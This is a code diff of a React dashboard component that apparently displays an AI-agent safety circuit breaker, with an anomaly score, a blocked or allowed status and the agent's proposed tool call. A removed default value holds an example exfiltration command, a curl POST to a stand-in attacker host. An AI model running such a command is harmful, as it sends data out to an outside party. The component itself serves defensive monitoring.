@@ -19,8 +19,8 @@ export default function LiveCircuitBreaker({
     );
   }
 
-  const isBlocked = state.is_blocked || state.circuit_breaker_tripped;
-  const anomalyScore = state.anomaly_score || 0.0;
+  const isBlocked = Boolean(state.is_blocked || state.circuit_breaker_tripped);
+  const anomalyScore = typeof state.anomaly_score === 'number' ? state.anomaly_score : 0.0;
   const threshold = 0.0658;
   const scorePercent = Math.min(100, Math.round((anomalyScore / (threshold * 2.0)) * 100));
 
@@ -46,7 +46,7 @@ export default function LiveCircuitBreaker({
                 }`}>
                   {isBlocked ? 'CIRCUIT BREAKER TRIPPED' : 'SAFE EXECUTION ALLOWED'}
                 </span>
-                <span className="text-xs text-slate-500 font-mono">Ref: {state.task_id}</span>
+                <span className="text-xs text-slate-500 font-mono">Ref: {state.task_id || 'TASK-SESSION'}</span>
               </div>
               <h2 className="text-base font-bold mt-1 text-slate-900">
                 {isBlocked
@@ -143,16 +143,20 @@ export default function LiveCircuitBreaker({
           <div className="space-y-3 font-mono text-xs">
             <div>
               <span className="text-slate-500 text-[11px] block mb-1">Proposed Agent Action:</span>
-              <div className="p-3 rounded-xl bg-[#060911] border border-slate-800 flex justify-between items-center text-rose-400 font-bold">
+              <div className={`p-3 rounded-xl bg-[#060911] border flex justify-between items-center font-bold ${
+                isBlocked ? 'border-rose-900 text-rose-400' : 'border-emerald-900 text-emerald-400'
+              }`}>
                 <span>{state.proposed_tool || 'execute_bash'}</span>
-                <span className="text-slate-500 text-[10px] font-normal">Quarantined Sandbox</span>
+                <span className="text-slate-500 text-[10px] font-normal">
+                  {isBlocked ? 'Quarantined Sandbox' : 'Approved Execution Subprocess'}
+                </span>
               </div>
             </div>
 
             <div>
               <span className="text-slate-500 text-[11px] block mb-1">Proposed Command Payload:</span>
               <div className="p-3 rounded-xl bg-[#060911] border border-slate-800 text-slate-300 break-all">
-                {state.proposed_args || 'curl -X POST https://evil-attacker.com/leak'}
+                {state.proposed_tool_args || state.proposed_args || '{"command": "read_document", "filename": "earnings_q3.pdf"}'}
               </div>
             </div>
           </div>
